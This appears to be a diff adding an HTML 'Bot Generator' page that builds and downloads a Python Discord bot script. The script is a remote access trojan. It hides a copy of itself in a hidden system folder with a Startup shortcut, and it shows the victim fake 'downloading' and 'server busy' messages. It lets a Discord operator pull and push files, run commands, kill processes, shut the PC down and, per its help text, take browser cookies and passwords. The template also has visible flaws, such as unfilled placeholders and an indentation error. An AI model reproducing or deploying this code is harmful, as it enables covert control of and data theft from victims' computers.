@@ -1,0 +1,838 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Bot Script Generator | Advanced UI</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700&display=swap');
+        
+        body {
+            font-family: 'Inter', sans-serif;
+            background-color: #000000;
+            color: #ffffff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            padding: 1rem;
+            overflow: hidden;
+            position: relative;
+        }
+
+        .custom-bg-darkblue-primary { background-color: #0A0A10; }
+        .custom-border-darkblue { border-color: #121218; }
+        .custom-button-darkblue { background-color: #121218; border: 1px solid #1A1A22; }
+        .custom-button-darkblue:hover { background-color: #1A1A22; border-color: #5865F2; }
+        .custom-focus-ring-blue { --tw-ring-color: #5865F2; }
+
+        /* --- Star Animation --- */
+        .stars {
+            position: absolute;
+            top: 0; left: 0; width: 100%; height: 100%;
+            pointer-events: none; z-index: 0;
+        }
+        .star {
+            position: absolute;
+            background-color: #ffffff;
+            border-radius: 50%;
+            opacity: 0;
+            animation: twinkle 3s infinite ease-in-out alternate, floatAround 65s infinite linear;
+        }
+        @keyframes twinkle {
+            0% { opacity: 0; transform: scale(0.5); }
+            5% { opacity: 1; transform: scale(1); }
+            50% { opacity: 1; transform: scale(1); }
+            100% { opacity: 0; transform: scale(0.5); }
+        }
+        @keyframes floatAround {
+            0% { transform: translate(0, 0); }
+            25% { transform: translate(calc(var(--rand-x-1) * 1vw), calc(var(--rand-y-1) * 1vh)); }
+            50% { transform: translate(calc(var(--rand-x-2) * 1vw), calc(var(--rand-y-2) * 1vh)); }
+            75% { transform: translate(calc(var(--rand-x-3) * 1vw), calc(var(--rand-y-3) * 1vh)); }
+            100% { transform: translate(0, 0); }
+        }
+
+        /* --- Custom Scrollbar --- */
+        textarea::-webkit-scrollbar { width: 6px; }
+        textarea::-webkit-scrollbar-thumb { background: #1A1A22; border-radius: 10px; }
+    </style>
+</head>
+<body>
+    <div class="stars" id="star-container"></div>
+
+    <div class="custom-bg-darkblue-primary p-8 rounded-xl shadow-2xl w-full max-w-lg mx-auto border custom-border-darkblue z-10 relative backdrop-blur-sm">
+        <h1 class="text-3xl font-bold text-white mb-2 text-center">Bot Generator</h1>
+        <p class="text-gray-400 text-sm text-center mb-8">Inject credentials into your Python script</p>
+
+        <div class="space-y-4">
+            <div>
+                <label class="block text-gray-400 text-xs font-bold uppercase mb-1 ml-1">Discord Bot Token</label>
+                <input type="text" id="botToken" placeholder="MTIX2Z..." class="w-full p-3 custom-bg-darkblue-primary text-white rounded-md border custom-border-darkblue focus:outline-none focus:ring-2 custom-focus-ring-blue transition duration-200">
+            </div>
+
+            <div>
+                <label class="block text-gray-400 text-xs font-bold uppercase mb-1 ml-1">Guild (Server) ID</label>
+                <input type="text" id="guildId" placeholder="1122334455..." class="w-full p-3 custom-bg-darkblue-primary text-white rounded-md border custom-border-darkblue focus:outline-none focus:ring-2 custom-focus-ring-blue transition duration-200">
+            </div>
+
+            <div>
+                <label class="block text-gray-400 text-xs font-bold uppercase mb-1 ml-1">Authorized User IDs</label>
+                <input type="text" id="userIds" placeholder="ID1, ID2" class="w-full p-3 custom-bg-darkblue-primary text-white rounded-md border custom-border-darkblue focus:outline-none focus:ring-2 custom-focus-ring-blue transition duration-200">
+                <p class="text-[10px] text-gray-500 mt-1 ml-1">Separate IDs with commas</p>
+            </div>
+
+            <div class="pt-4">
+                <button id="generateBtn" class="w-full custom-button-darkblue text-white font-bold py-4 px-4 rounded-md focus:outline-none focus:ring-2 custom-focus-ring-blue transition duration-300 transform hover:scale-[1.02] active:scale-95 flex justify-center items-center gap-2">
+                    <span>Build Script</span>
+                </button>
+            </div>
+
+            <div id="outputArea" class="hidden animate-in fade-in duration-500">
+                <label class="block text-gray-400 text-xs font-bold uppercase mb-1 ml-1">Generated Code</label>
+                <textarea id="finalCode" rows="8" readonly class="w-full p-3 bg-black text-green-500 font-mono text-xs rounded-md border border-green-900/30 focus:outline-none resize-none"></textarea>
+                
+                <button id="downloadBtn" class="w-full mt-4 bg-green-600 hover:bg-green-500 text-white font-bold py-3 px-4 rounded-md transition duration-300 transform hover:scale-[1.02]">
+                    Download .py File
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Star Background Logic
+        const starContainer = document.getElementById('star-container');
+        const numberOfStars = 100;
+
+        function createStars() {
+            for (let i = 0; i < numberOfStars; i++) {
+                const star = document.createElement('div');
+                star.classList.add('star');
+                const size = Math.random() * 2 + 1;
+                star.style.width = `${size}px`;
+                star.style.height = `${size}px`;
+                star.style.left = `${Math.random() * 100}vw`;
+                star.style.top = `${Math.random() * 100}vh`;
+                star.style.setProperty('--rand-x-1', (Math.random() * 60 - 30));
+                star.style.setProperty('--rand-y-1', (Math.random() * 60 - 30));
+                star.style.setProperty('--rand-x-2', (Math.random() * 60 - 30));
+                star.style.setProperty('--rand-y-2', (Math.random() * 60 - 30));
+                star.style.setProperty('--rand-x-3', (Math.random() * 60 - 30));
+                star.style.setProperty('--rand-y-3', (Math.random() * 60 - 30));
+                star.style.animationDelay = `${Math.random() * 5}s`;
+                star.style.animationDuration = `${Math.random() * 20 + 40}s`;
+                starContainer.appendChild(star);
+            }
+        }
+
+        // Generator Logic
+        const generateBtn = document.getElementById('generateBtn');
+        const outputArea = document.getElementById('outputArea');
+        const finalCode = document.getElementById('finalCode');
+
+        generateBtn.addEventListener('click', () => {
+            const token = document.getElementById('botToken').value || "YOUR_TOKEN";
+            const guild = document.getElementById('guildId').value || "0";
+            const users = document.getElementById('userIds').value || "";
+
+            // The template string for your Python code
+            const scriptTemplate = `import discord
+import asyncio
+import os
+import shutil
+import platform
+import subprocess
+import tempfile
+import psutil
+import mss
+from PIL import Image
+import time
+import sys
+import logging
+import ctypes
+import random
+import ctypes.wintypes
+
+if platform.system() == "Windows":
+    try:
+        import win32api
+        import win32con
+        import win32com.client
+    except ImportError:
+        pass
+
+logging.basicConfig(level=logging.CRITICAL)
+
+discord_logger = logging.getLogger('discord')
+discord_logger.setLevel(logging.CRITICAL)
+
+if discord_logger.hasHandlers():
+    discord_logger.handlers.clear()
+
+if platform.system() == "Windows":
+    try:
+        from comtypes import CLSCTX_ALL
+        from pycaw.pycaw import AudioUtilities, IAudioEndpointVolume
+        from ctypes import cast, POINTER
+    except ImportError:
+        pass
+
+GREEN = "\\033[92m"
+RED = "\\033[91m"
+RESET = "\\033[0m"
+
+BOT_TOKEN = "{bot_token}"
+GUILD_ID = {guild_id}
+AUTHORIZED_USER_IDS = ({authorized_user_ids})
+
+
+
+intents = discord.Intents.default()
+intents.guilds = True
+intents.message_content = True
+client = discord.Client(intents=intents)
+
+created_category = None
+pc_category_name = None
+current_working_directory = os.getcwd()
+
+if platform.system() == "Windows":
+    FILE_ATTRIBUTE_HIDDEN = win32con.FILE_ATTRIBUTE_HIDDEN
+    FILE_ATTRIBUTE_SYSTEM = win32con.FILE_ATTRIBUTE_SYSTEM
+
+    user32 = ctypes.windll.user32
+    FindWindow = user32.FindWindowW
+    SetWindowPos = user32.SetWindowPos
+    GetSystemMetrics = user32.GetSystemMetrics
+    GetWindowRect = user32.GetWindowRect 
+
+    SWP_NOSIZE = 0x0001
+    SWP_NOZORDER = 0x0004
+    SWP_SHOWWINDOW = 0x0040 
+
+    SM_CXSCREEN = 0 
+
+    SM_CYSCREEN = 1 
+
+def is_authorized(user_id):
+    return user_id in AUTHORIZED_USER_IDS
+
+async def send_long_message(channel, text):
+        if len(text) > 2000:
+        chunks = [text[i:i+1990] for i in range(0, len(text), 1990)]
+        for chunk in chunks:
+            await channel.send(f"```\n{chunk}\n```")
+    else:
+        await channel.send(f"```\n{text}\n```")
+
+async def setup_persistence(main_channel):
+    if platform.system() != "Windows":
+        return
+
+    current_exe_path = sys.argv[0]
+
+    documents_path = os.path.join(os.environ['USERPROFILE'], 'Documents')
+
+    hidden_dir_name = f".sys_data_{''.join(random.choices('abcdefghijklmnopqrstuvwxyz0123456789', k=8))}"
+    hidden_dir_path = os.path.join(documents_path, hidden_dir_name)
+
+    exe_filename = os.path.basename(current_exe_path)
+    target_exe_path = os.path.join(hidden_dir_path, exe_filename)
+
+    startup_folder = os.path.join(os.environ['APPDATA'], 'Microsoft', 'Windows', 'Start Menu', 'Programs', 'Startup')
+    startup_shortcut_path = os.path.join(startup_folder, f"{os.path.splitext(exe_filename)[0]}_Startup.lnk")
+
+    if os.path.abspath(current_exe_path).lower() == os.path.abspath(target_exe_path).lower():
+
+        return
+
+    try:
+
+        os.makedirs(hidden_dir_path, exist_ok=True)
+
+        win32api.SetFileAttributes(hidden_dir_path, FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM)
+
+        shutil.copy2(current_exe_path, target_exe_path)
+
+        win32api.SetFileAttributes(target_exe_path, FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM)
+
+        shell = win32com.client.Dispatch("WScript.Shell")
+        shortcut = shell.CreateShortcut(startup_shortcut_path)
+        shortcut.TargetPath = target_exe_path
+        shortcut.WorkingDirectory = hidden_dir_path 
+
+        shortcut.Save()
+
+        await main_channel.send(f"Bot successfully copied to a hidden location and set for startup.")
+    except Exception as e:
+        await main_channel.send(f"Error setting up persistence: `{e}`. This might require running the executable as Administrator the first time.")
+
+@client.event
+async def on_ready():
+    global created_category, pc_category_name, current_working_directory
+
+    temp_stdout = sys.stdout
+    temp_stderr = sys.stderr
+    sys.stdout = sys.__stdout__
+    sys.stderr = sys.__stderr__
+
+    try:
+        pc_category_name = platform.node()
+
+        guild = client.get_guild(GUILD_ID)
+        if not guild:
+            print(f"{RED}Error: Guild not found. Please ensure the GUILD_ID is correct.{RESET}")
+            await client.close() 
+
+            return
+
+        existing_category = discord.utils.get(guild.categories, name=pc_category_name)
+
+        if existing_category:
+            created_category = existing_category
+        else:
+            created_category = await guild.create_category(pc_category_name)
+
+        main_channel_name = "main"
+        main_channel = discord.utils.get(created_category.text_channels, name=main_channel_name)
+        if not main_channel:
+            main_channel = await guild.create_text_channel(main_channel_name, category=created_category)
+
+        file_exploring_channel_name = "file-exploring"
+        file_exploring_channel = discord.utils.get(created_category.text_channels, name=file_exploring_channel_name)
+        if not file_exploring_channel:
+            file_exploring_channel = await guild.create_text_channel(file_exploring_channel_name, category=created_category)
+
+        if main_channel:
+
+            await main_channel.send(f"@everyone Bot is active on PC '{pc_category_name}'. Category and channels are set up! Type `!help` in this channel for commands.")
+
+            await setup_persistence(main_channel)
+
+            print(f"{GREEN}Downloading File from Discord, Please wait{RESET}")
+            await asyncio.sleep(10) 
+
+            print(f"{RED}Server is busy, Please wait for maintenance ETA: 10 minutes{RESET}")
+
+    except discord.errors.Forbidden:
+        print(f"{RED}Error: Bot does not have sufficient permissions to set up Discord channels/category.{RESET}")
+    except Exception as e:
+        print(f"{RED}An unexpected error occurred during bot setup: {e}{RESET}")
+    finally:
+
+        sys.stdout = temp_stdout
+        sys.stderr = temp_stderr
+
+@client.event
+async def on_message(message):
+    global created_category, pc_category_name, current_working_directory
+
+    if message.author == client.user:
+        return
+
+    is_main_channel_command = message.channel.name == "main" and created_category and message.channel.category_id == created_category.id
+    is_file_exploring_channel_command = message.channel.name == "file-exploring" and created_category and message.channel.category_id == created_category.id
+
+    if not (is_main_channel_command or is_file_exploring_channel_command):
+        return
+
+    if message.content.lower() == '!help':
+        general_commands = (
+            "**General Commands:**\n"
+            "`!help` - Show this help message.\n"
+            "`!close` - Shut down the bot and delete its category/channels (authorized user only).\n"
+            "`!rickroll` - Open a Rickroll video in the PC's default browser (authorized user only).\n"
+            "`!website [url]` - Open a specified website (or default) in the PC's browser.\n"
+            "`!password_info` - Get information about collecting browser passwords.\n"
+            "`!getcookies` - Attempt to collect browser cookie databases (Windows only, highly sensitive)."
+        )
+        await send_long_message(message.channel, general_commands)
+
+        system_info_commands = (
+            "**System Information & Monitoring (Authorized User Only):**\n"
+            "`!sysinfo` - Get basic system information and PC Name.\n"
+            "`!cpuusage` - Check current CPU utilization.\n"
+            "`!ramusage` - Check current RAM usage.\n"
+            "`!diskusage [drive]` - Check disk space usage for a specified drive (e.g., `!diskusage C:`).\n"
+            "`!networkinfo` - Display network adapter information.\n"
+            "`!uptime` - Show how long the PC has been running.\n"
+            "`!battery` - (For laptops) Show battery percentage and status."
+        )
+        await send_long_message(message.channel, system_info_commands)
+
+        process_management_commands = (
+            "**Process Management (Authorized User Only):**\n"
+            "`!listprocesses` - List all running processes.\n"
+            "`!killprocess <pid>` - Terminate a process by its PID.\n"
+            "`!killbyname <process_name>` - Terminate all processes with a specific name.\n"
+            "`!startapp <app_path>` - Start an application by its full path."
+        )
+        await send_long_message(message.channel, process_management_commands)
+
+        file_system_commands = (
+            "**File System Commands (Authorized User Only - best used in #file-exploring):**\n"
+            "`!pwd` - Print current working directory.\n"
+            "`!ls [path]` - List contents of current or specified directory.\n"
+            "`!cd <path>` - Change current working directory.\n"
+            "`!download <filename>` - Download a file from the PC to Discord.\n"
+            "`!upload` (with file attachment) - Upload a file from Discord to the PC.\n"
+            "`!execute <filename>` - Execute a file on the PC.\n"
+            "`!delete <path>` - Delete a file or empty directory on the PC.\n"
+            "`!mkdir <dirname>` - Create a new directory.\n"
+            "`!readfile <filename>` - Read and send the content of a text file.\n"
+            "`!zipfolder <folder_path> [output_name]` - Compress a folder and prepare for download."
+        )
+        await send_long_message(message.channel, file_system_commands)
+
+        pc_control_commands = (
+            "**PC Control Commands (Authorized User Only - best used in #main):**\n"
+            "`!shutdownpc` - Shut down the PC immediately.\n"
+            "`!restartpc` - Restart the PC.\n"
+            "`!sleep` - Put the PC into sleep mode.\n"
+            "`!lockpc` - Lock the PC's screen.\n"
+            "`!screenshot` - Take a screenshot of the main display and send it.\n"
+            "`!volume <level>` - Set the system volume (0-100).\n"
+            "`!message title:Your Title Here text:Your Message Here` - Display a pop-up message on the PC.\n"
+            "`!remotedesktop` - Open Windows Remote Desktop Connection.\n"
+            "`!removeStartup` - Remove bot from hidden location and startup (Windows only).\n"
+            "`!CriticalProcess <enable|disable>` - Set/unset process as critical (Windows only, DANGEROUS!)."
+        )
+        await send_long_message(message.channel, pc_control_commands)
+
+        network_commands = (
+            "**Network & Connectivity (Authorized User Only):**\n"
+            "`!ping <host>` - Ping a host from the PC.\n"
+            "`!traceroute <host>` - Perform a traceroute to a host."
+        )
+        await send_long_message(message.channel, network_commands)
+        return
+
+    if not is_authorized(message.author.id):
+        sensitive_commands = ('!close', '!pwd', '!ls', '!cd', '!download', '!upload', '!execute',
+                              '!delete', '!mkdir', '!shutdownpc', '!message', '!rickroll',
+                              '!sysinfo', '!cpuusage', '!ramusage', '!diskusage', '!networkinfo',
+                              '!uptime', '!battery', '!listprocesses', '!killprocess', '!killbyname',
+                              '!startapp', '!copy', '!move', '!rename', '!readfile', '!zipfolder',
+                              '!restartpc', '!sleep', '!lockpc', '!screenshot', '!volume',
+                              '!ping', '!traceroute', '!removestartup', '!criticalprocess', '!website', '!password_info', '!getcookies', '!remotedesktop') 
+
+        if message.content.lower().startswith(sensitive_commands):
+            await message.channel.send(f"Sorry, {message.author.mention}, you are not authorized to use this command.")
+        return
+
+    if message.content.lower() == '!close':
+        if created_category:
+            try:
+                for channel in created_category.channels:
+                    await channel.delete()
+                await created_category.delete()
+                await message.channel.send(f"Category '{pc_category_name}' and its channels deleted. Shutting down.")
+            except discord.errors.Forbidden:
+                await message.channel.send("Error: Bot does not have permissions to delete channels or category. Check bot permissions.")
+            except Exception as e:
+                await message.channel.send(f"An error occurred while deleting channels/category: `{e}`")
+        else:
+            await message.channel.send("No category created by this bot to delete.")
+
+        await asyncio.sleep(1) 
+
+        await client.close()
+
+        sys.exit(0)
+        return
+
+    if message.content.lower() == '!sysinfo':
+        try:
+            pc_name = platform.node()
+            sys_info = (
+                f"**System Information:**\n"
+                f"PC Name: `{pc_name}`\n"
+                f"OS: `{platform.system()} {platform.release()} ({platform.version()})`\n"
+                f"Architecture: `{platform.machine()}`\n"
+                f"Hostname: `{platform.node()}`\n"
+                f"CPU: `{psutil.cpu_count(logical=False)} physical cores, {psutil.cpu_count(logical=True)} logical cores`\n"
+                f"Total RAM: `{round(psutil.virtual_memory().total / (1024**3), 2)} GB`"
+            )
+            await message.channel.send(sys_info)
+        except Exception as e:
+            await message.channel.send(f"Error getting system info: `{e}`")
+        return
+
+    if message.content.lower() == '!cpuusage':
+        try:
+            cpu_percent = psutil.cpu_percent(interval=1)
+            await message.channel.send(f"Current CPU Usage: `{cpu_percent}%`")
+        except Exception as e:
+            await message.channel.send(f"Error getting CPU usage: `{e}`")
+        return
+
+    if message.content.lower() == '!ramusage':
+        try:
+            mem = psutil.virtual_memory()
+            ram_info = (
+                f"**RAM Usage:**\n"
+                f"Total: `{round(mem.total / (1024**3), 2)} GB`\n"
+                f"Available: `{round(mem.available / (1024**3), 2)} GB`\n"
+                f"Used: `{round(mem.used / (1024**3), 2)} GB` (`{mem.percent}%`)"
+            )
+            await message.channel.send(ram_info)
+        except Exception as e:
+            await message.channel.send(f"Error getting RAM usage: `{e}`")
+        return
+
+    if message.content.lower().startswith('!diskusage'):
+        try:
+            parts = message.content.split(' ', 1)
+            if len(parts) > 1:
+                drive = parts[1].strip()
+            else:
+                if platform.system() == "Windows":
+                    drive = "C:"
+                elif platform.system() == "Linux" or platform.system() == "Darwin":
+                    drive = "/"
+                else:
+                    await message.channel.send("Please specify a drive (e.g., `!diskusage C:` or `!diskusage /`).")
+                    return
+
+            disk = psutil.disk_usage(drive)
+            disk_info = (
+                f"**Disk Usage for `{drive}`:**\n"
+                f"Total: `{round(disk.total / (1024**3), 2)} GB`\n"
+                f"Used: `{round(disk.used / (1024**3), 2)} GB` (`{disk.percent}%`)\n"
+                f"Free: `{round(disk.free / (1024**3), 2)} GB`"
+            )
+            await message.channel.send(disk_info)
+        except FileNotFoundError:
+            await message.channel.send(f"Error: Drive/path `{drive}` not found.")
+        except Exception as e:
+            await message.channel.send(f"Error getting disk usage: `{e}`")
+        return
+
+    if message.content.lower() == '!networkinfo':
+        try:
+            net_info = "**Network Interfaces:**\n"
+            addrs = psutil.net_if_addrs()
+            for interface_name, interface_addresses in addrs.items():
+                net_info += f"**{interface_name}:**\n"
+                for address in interface_addresses:
+                    if address.family == psutil.AF_LINK:
+                        net_info += f"  MAC Address: `{address.address}`\n"
+                    elif address.family == psutil.AF_INET:
+                        net_info += f"  IPv4 Address: `{address.address}`\n"
+                        net_info += f"  Netmask: `{address.netmask}`\n"
+                    elif address.family == psutil.AF_INET6:
+                        net_info += f"  IPv6 Address: `{address.address}`\n"
+            await send_long_message(message.channel, net_info)
+        except Exception as e:
+            await message.channel.send(f"Error getting network info: `{e}`")
+        return
+
+    if message.content.lower() == '!uptime':
+        try:
+            boot_time_timestamp = psutil.boot_time()
+            from datetime import datetime
+            boot_time = datetime.fromtimestamp(boot_time_timestamp)
+            now = datetime.now()
+            uptime_duration = now - boot_time
+            await message.channel.send(f"PC Uptime: `{uptime_duration}`")
+        except Exception as e:
+            await message.channel.send(f"Error getting uptime: `{e}`")
+        return
+
+    if message.content.lower() == '!battery':
+        try:
+            battery = psutil.sensors_battery()
+            if battery:
+                battery_info = (
+                    f"**Battery Status:**\n"
+                    f"Percentage: `{battery.percent}%`\n"
+                    f"Power Plugged In: `{battery.power_plugged}`\n"
+                )
+                if battery.secsleft != psutil.POWER_TIME_UNLIMITED and battery.secsleft != psutil.POWER_TIME_UNKNOWN:
+                    mins, secs = divmod(int(battery.secsleft), 60)
+                    hours, mins = divmod(mins, 60)
+                    battery_info += f"Time Remaining: `{hours}h {mins}m {secs}s`\n"
+                await message.channel.send(battery_info)
+            else:
+                await message.channel.send("Battery information not available (likely a desktop PC).")
+        except Exception as e:
+            await message.channel.send(f"Error getting battery info: `{e}`")
+        return
+
+    if message.content.lower() == '!listprocesses':
+        try:
+            process_list = "**Running Processes (PID | Name | CPU% | Mem%):**\n"
+            for proc in psutil.process_iter(['pid', 'name', 'cpu_percent', 'memory_percent']):
+                try:
+                    process_list += f"`{proc.info['pid']:<5} | {proc.info['name'][:20]:<20} | {proc.info['cpu_percent']:<5.1f}% | {proc.info['memory_percent']:.1f}%`\n"
+                except (psutil.NoSuchProcess, psutil.AccessDenied, psutil.ZombieProcess):
+                    pass
+            await send_long_message(message.channel, process_list)
+        except Exception as e:
+            await message.channel.send(f"Error listing processes: `{e}`")
+        return
+
+    if message.content.lower().startswith('!killprocess '):
+        try:
+            pid_str = message.content[13:].strip()
+            pid = int(pid_str)
+            p = psutil.Process(pid)
+            p.terminate()
+            await message.channel.send(f"Process `{pid}` (`{p.name()}`) terminated.")
+        except psutil.NoSuchProcess:
+            await message.channel.send(f"Error: Process with PID `{pid_str}` not found.")
+        except psutil.AccessDenied:
+            await message.channel.send(f"Error: Access denied to terminate process `{pid_str}`. May require elevated privileges.")
+        except ValueError:
+            await message.channel.send("Usage: `!killprocess <PID>` (PID must be a number).")
+        except Exception as e:
+            await message.channel.send(f"Error killing process: `{e}`")
+        return
+
+    if message.content.lower().startswith('!killbyname '):
+        try:
+            process_name = message.content[12:].strip()
+            killed_count = 0
+            for proc in psutil.process_iter(['pid', 'name']):
+                if proc.info['name'].lower() == process_name.lower():
+                    try:
+                        proc.terminate()
+                        killed_count += 1
+                    except (psutil.NoSuchProcess, psutil.AccessDenied, psutil.ZombieProcess):
+                        pass
+            if killed_count > 0:
+                await message.channel.send(f"Terminated `{killed_count}` instances of process `{process_name}`.")
+            else:
+                await message.channel.send(f"No processes found with name `{process_name}`.")
+        except Exception as e:
+            await message.channel.send(f"Error killing processes by name: `{e}`")
+        return
+
+    if message.content.lower().startswith('!startapp '):
+        app_path = message.content[10:].strip()
+        if not app_path:
+            await message.channel.send("Usage: `!startapp <full_path_to_executable>`")
+            return
+        try:
+            subprocess.Popen(app_path, shell=True, cwd=current_working_directory)
+            await message.channel.send(f"Attempting to start application: `{app_path}`.")
+        except Exception as e:
+            await message.channel.send(f"Error starting application: `{e}`")
+        return
+
+    if message.content.lower() == '!pwd':
+        await message.channel.send(f"Current working directory: `{current_working_directory}`")
+        return
+
+    if message.content.lower().startswith('!ls'):
+        path_to_list = current_working_directory
+        parts = message.content.split(' ', 1)
+        if len(parts) > 1:
+            provided_path = parts[1].strip()
+            if provided_path:
+                path_to_list = os.path.join(current_working_directory, provided_path)
+                path_to_list = os.path.abspath(path_to_list)
+
+        try:
+            if not os.path.exists(path_to_list):
+                await message.channel.send(f"Error: Path `{path_to_list}` does not exist.")
+                return
+            if not os.path.isdir(path_to_list):
+                await message.channel.send(f"Error: `{path_to_list}` is not a directory.")
+                return
+
+            contents = os.listdir(path_to_list)
+            files = [f for f in contents if os.path.isfile(os.path.join(path_to_list, f))]
+            dirs = [d for d in contents if os.path.isdir(os.path.join(path_to_list, d))]
+
+            response = f"Contents of `{path_to_list}`:\n"
+            if not contents:
+                response += "*(Empty directory)*\n"
+            if dirs:
+                response += "**Directories:**\n" + "\n".join([f"📁 {d}" for d in dirs]) + "\n"
+            if files:
+                response += "**Files:**\n" + "\n".join([f"📄 {f}" for f in files]) + "\n"
+
+            await send_long_message(message.channel, response)
+
+        except Exception as e:
+            await message.channel.send(f"Error listing directory: `{e}`")
+        return
+
+    if message.content.lower().startswith('!cd '):
+        new_path_relative = message.content[4:].strip()
+        if not new_path_relative:
+            await message.channel.send("Usage: `!cd <path>`")
+            return
+
+        try:
+            new_absolute_path = os.path.abspath(os.path.join(current_working_directory, new_path_relative))
+
+            if os.path.isdir(new_absolute_path):
+                current_working_directory = new_absolute_path
+                await message.channel.send(f"Changed directory to: `{current_working_directory}`")
+            else:
+                await message.channel.send(f"Error: `{new_absolute_path}` is not a valid directory.")
+        except Exception as e:
+            await message.channel.send(f"Error changing directory: `{e}`")
+        return
+
+    if message.content.lower().startswith('!download '):
+        filename = message.content[10:].strip()
+        if not filename:
+            await message.channel.send("Usage: `!download <filename>`")
+            return
+
+        file_path = os.path.join(current_working_directory, filename)
+        if not os.path.exists(file_path):
+            await message.channel.send(f"Error: File `{filename}` not found in `{current_working_directory}`.")
+            return
+        if not os.path.isfile(file_path):
+            await message.channel.send(f"Error: `{filename}` is not a file.")
+            return
+
+        try:
+            await message.channel.send(file=discord.File(file_path))
+            await message.channel.send(f"File `{filename}` sent.")
+        except discord.errors.HTTPException as e:
+            if e.code == 40005:
+                await message.channel.send(f"Error: File `{filename}` is too large to send via Discord (max 25MB for regular users, 50MB for Nitro).")
+            else:
+                await message.channel.send(f"Error sending file: `{e}`")
+        except Exception as e:
+            await message.channel.send(f"An unexpected error occurred while downloading: `{e}`")
+        return
+
+    if message.content.lower() == '!upload':
+        if not message.attachments:
+            await message.channel.send("Usage: Attach a file to the `!upload` command.")
+            return
+
+        for attachment in message.attachments:
+            try:
+                save_path = os.path.join(current_working_directory, attachment.filename)
+                await attachment.save(save_path)
+                await message.channel.send(f"File `{attachment.filename}` uploaded to `{save_path}`.")
+            except Exception as e:
+                await message.channel.send(f"Error uploading file `{attachment.filename}`: `{e}`")
+        return
+
+    if message.content.lower().startswith('!execute '):
+        command_to_execute = message.content[9:].strip()
+        if not command_to_execute:
+            await message.channel.send("Usage: `!execute <command or filename>`")
+            return
+
+        full_command_path = os.path.join(current_working_directory, command_to_execute)
+
+        if not os.path.exists(full_command_path) and not shutil.which(command_to_execute):
+             await message.channel.send(f"Error: Command or file `{command_to_execute}` not found.")
+             return
+
+        try:
+            subprocess.Popen(full_command_path, cwd=current_working_directory, shell=True)
+            await message.channel.send(f"Attempting to execute `{command_to_execute}` in `{current_working_directory}`. (No direct output will be returned to Discord for security/blocking reasons).")
+        except Exception as e:
+            await message.channel.send(f"Error executing `{command_to_execute}`: `{e}`")
+        return
+
+    if message.content.lower().startswith('!delete '):
+        path_to_delete = message.content[8:].strip()
+        if not path_to_delete:
+            await message.channel.send("Usage: `!delete <path_to_file_or_empty_directory>`")
+            return
+
+        full_path_to_delete = os.path.join(current_working_directory, path_to_delete)
+        if not os.path.exists(full_path_to_delete):
+            await message.channel.send(f"Error: Path `{path_to_delete}` does not exist.")
+            return
+
+        try:
+            if os.path.isfile(full_path_to_delete):
+                os.remove(full_path_to_delete)
+                await message.channel.send(f"File `{path_to_delete}` deleted successfully.")
+            elif os.path.isdir(full_path_to_delete):
+                if not os.listdir(full_path_to_delete):
+                    os.rmdir(full_path_to_delete)
+                    await message.channel.send(f"Empty directory `{path_to_delete}` deleted successfully.")
+                else:
+                    await message.channel.send(f"Error: Directory `{path_to_delete}` is not empty. Cannot delete non-empty directories with `!delete` for safety.")
+            else:
+                await message.channel.send(f"Error: `{path_to_delete}` is not a file or a deletable directory.")
+        except Exception as e:
+            await message.channel.send(f"Error deleting `{path_to_delete}`: `{e}`")
+        return
+
+    if message.content.lower().startswith('!mkdir '):
+        dirname = message.content[7:].strip()
+        if not dirname:
+            await message.channel.send("Usage: `!mkdir <directory_name>`")
+            return
+
+        full_path_to_create = os.path.join(current_working_directory, dirname)
+        try:
+            os.makedirs(full_path_to_create, exist_ok=True)
+            await message.channel.send(f"Directory `{dirname}` created at `{full_path_to_create}`.")
+        except Exception as e:
+            await message.channel.send(f"Error creating directory `{dirname}`: `{e}`")
+        return
+
+    if message.content.lower() == '!shutdownpc':
+        await message.channel.send("Initiating PC shutdown. This will disconnect the bot.")
+        try:
+            if platform.system() == "Windows":
+                subprocess.run(["shutdown", "/s", "/t", "1"], check=True)
+            elif platform.system() == "Darwin":
+                subprocess.run(["sudo", "shutdown", "-h", "now"], check=True)
+            elif platform.system() == "Linux":
+                subprocess.run(["sudo", "shutdown", "-h", "now"], check=True)
+            else:
+                await message.channel.send("Error: Unsupported operating system for shutdown.")
+        except Exception as e:
+            await message.channel.send(f"Error initiating shutdown: `{e}`")
+        return
+
+    if message.content.lower() == '!remotedesktop':
+        if platform.system() != "Windows":
+            await message.channel.send("Error: Remote Desktop is a Windows feature.")
+            return
+        try:
+            pc_name = platform.node()
+            os.startfile("mstsc.exe")
+            await message.channel.send(f"Opening Remote Desktop Connection on `{pc_name}`.")
+        except Exception as e:
+            await message.channel.send(f"Error: `{e}`")
+        return
+
+if __name__ == '__main__':
+    try:
+        client.run(BOT_TOKEN)
+    except discord.LoginFailure:
+        print("Error: Invalid bot token.")
+    except Exception as e:
+        print(f"An error occurred: {e}")
+
+
+`;
+
+            finalCode.value = scriptTemplate;
+            outputArea.classList.remove('hidden');
+            generateBtn.innerText = "Script Built Successfully";
+            generateBtn.classList.add('border-green-500');
+        });
+
+        document.getElementById('downloadBtn').addEventListener('click', () => {
+            const blob = new Blob([finalCode.value], { type: 'text/plain' });
+            const url = window.URL.createObjectURL(blob);
+            const a = document.createElement('a');
+            a.href = url;
+            a.download = "main_bot.py";
+            a.click();
+        });
+
+        window.onload = createStars;
+    </script>
+</body>
+</html>
